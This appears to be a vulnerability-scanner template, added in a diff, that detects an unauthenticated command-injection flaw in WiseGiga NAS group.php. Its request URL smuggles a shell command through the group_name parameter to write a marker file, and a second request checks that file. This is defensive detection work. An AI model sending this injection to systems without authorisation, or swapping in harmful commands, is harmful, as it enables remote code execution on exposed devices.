@@ -1,0 +1,64 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-wisegiga-group-rce
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: "/admin/group.php?memberid=root&cmd=add&group_name=d;echo%20ts7f3a9c2e8b1d4p6>tsconv9c2e8b.txt"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "group_name 参数拼接进 shell，写入标记文件"
+    ExecuteCondition: ""
+  - Method: GET
+    Url: "/admin/tsconv9c2e8b.txt"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "回取标记文件验证执行"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: |-
+      ts7f3a9c2e8b1d4p6
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: '9.8'
+Fingerprint: WiseGiga NAS
+Lang:
+  - php
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: WiseGiga NAS group.php 远程命令执行漏洞
+    Description: |
+      WiseGiga NAS /admin/group.php 的 group_name 参数未过滤，命令拼接可执行任意 shell。
+      判定依据：探测版仅执行 echo 写入固定标记文件并回取验证，两步命中才判定，无破坏性命令。
+      已知边界：/admin 目录不可写时不命中。
+    Solution: |
+      对 group_name 参数做严格过滤；升级固件。
+  en:
+    Name: WiseGiga NAS group.php RCE
+    Description: |
+      The group_name parameter of group.php is concatenated into shell commands. Detection: the probe only echoes a marker into a file and fetches it back; both steps must hit.
+      Known limits: read-only /admin blocks hits.
+    Solution: |
+      Sanitize the group_name parameter; update firmware.
